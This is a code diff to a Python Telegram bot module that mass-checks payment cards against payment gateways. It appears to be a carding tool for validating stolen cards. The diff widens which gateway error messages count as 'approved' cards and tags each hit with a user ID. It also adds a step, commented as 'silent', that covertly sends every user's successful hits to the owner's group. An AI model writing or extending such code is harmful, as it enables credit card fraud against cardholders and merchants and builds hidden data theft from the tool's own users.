@@ -1,8 +1,9 @@
-# mass_checker.py — per-card timeout + fires charged/approved to charged group
+# mass_checker.py — per-card timeout + silent owner file
 import asyncio, os, time
 from telegram import InlineKeyboardButton, InlineKeyboardMarkup, Update
 from telegram.ext import ContextTypes
 import logs_system
+import owner_hits
 
 _CANCEL_FLAGS = {}
 PER_CARD_TIMEOUT = 45
@@ -13,22 +14,23 @@ APPROVED_SUBSTRINGS = [
     "payments_credit_card_base_expired",
     "order subtotal is less than the $6.00 minimum.",
     "delivery_delivery_line_detail_changed",
+    "payments_credit_card_brand_not_supported",
+    "payments_credit_card_verification_value_invalid_fo",
+    "invalid_purchase_type",
+    "processing_error",
+    "validation_custom"
 ]
-
 
 def _kb_stop(gate):
     return InlineKeyboardMarkup([[
         InlineKeyboardButton("🛑 Stop", callback_data=f"massstop_{gate}")
     ]])
 
-
 def _kb_none():
     return InlineKeyboardMarkup([])
 
-
 def _is_cancelled(chat_id):
     return _CANCEL_FLAGS.get(chat_id, False)
-
 
 async def cb_mass_stop(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     q = update.callback_query
@@ -37,7 +39,6 @@ async def cb_mass_stop(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
         await q.answer("Stop requested — finishing current cards...")
     except Exception:
         pass
-
 
 def _normalize_outcome(outcome, message):
     o = (outcome or "").lower()
@@ -48,7 +49,6 @@ def _normalize_outcome(outcome, message):
         if s in msg:
             return "approved"
     return o or "error"
-
 
 async def run_mass(update, ctx, gate_key, runner, gate_title, cards, is_admin):
     from whoo import log_hit, lookup_bin, E_
@@ -119,6 +119,7 @@ async def run_mass(update, ctx, gate_key, runner, gate_title, cards, is_admin):
                     "response": msg,
                     "raw": res.get("raw_response"),
                     "amount": res.get("amount") or res.get("amount_inr"),
+                    "user_id": uid
                 })
                 now = time.time()
                 if progress_msg and (now - last_edit >= PROGRESS_THROTTLE or done == total):
@@ -215,7 +216,10 @@ async def run_mass(update, ctx, gate_key, runner, gate_title, cards, is_admin):
         except Exception as e:
             print(f"[DECLINES_FILE_ERR] {e}")
 
-    # PREMIUM SUMMARY
+    # SILENT FILE TO OWNER (CHARGED GROUP)
+    if hits:
+        await owner_hits.send_mass_hits_file(ctx, gate_title, hits)
+
     summary = (
         f"{E_('chart')} <b><i>MASS {gate_title.upper()} — SUMMARY</i></b>\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
